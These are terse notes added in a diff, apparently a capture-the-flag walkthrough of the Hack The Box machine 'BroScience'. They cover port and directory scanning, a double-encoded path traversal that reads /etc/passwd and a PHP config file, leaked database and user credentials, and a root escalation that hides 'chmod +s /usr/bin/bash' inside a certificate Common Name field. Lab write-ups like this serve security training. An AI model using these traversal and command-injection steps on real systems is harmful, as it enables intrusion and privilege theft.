@@ -1,0 +1,26 @@
+$ nmap -sV -sC -Pn -p-10.10.11.195
+→ https://broscience.htb/
+$ gobuster dir -w /…/ -u https://broscience.htb/ -k
+→ login.php
+$ curl -k https://broscience.htb/includes/img.php?path=..%25%32%66..%25%32%66..%25%32%66..%25%32%66..%25%32%66..%25%32%66etc%25%32%66passwd
+/ = %2f = %25%32%66
+
+$ curl -k https://broscience.htb/includes/img.php?path=..%25%32%66..%25%32%66..%25%32%66..%25%32%66..%25%32%66..%25%32%66var%25%32%66www%25%32%66html%25%32%66utils.php > utils.php
+→ Code generation Algorithm 
+
+$db_host = localhost
+$db_port = 5432
+$db_name = broscience
+$db_user=dbuser
+$db_pass=RangeOfMotion%777
+$db_salt=NaCl
+
+user: bill
+pass: iluvhorsesandgym
+
+
+→ certificate generation
+bill$ openssl req -x509 -sha256 -nodes -newkey rsa:4096 -keyout /tmp/temp.key -out /home/bill/Certs/broscience.crt -days 1
+Common Name: $(chmod +s /usr/bin/bash)
+
+bill$ /usr/bin/bash -p
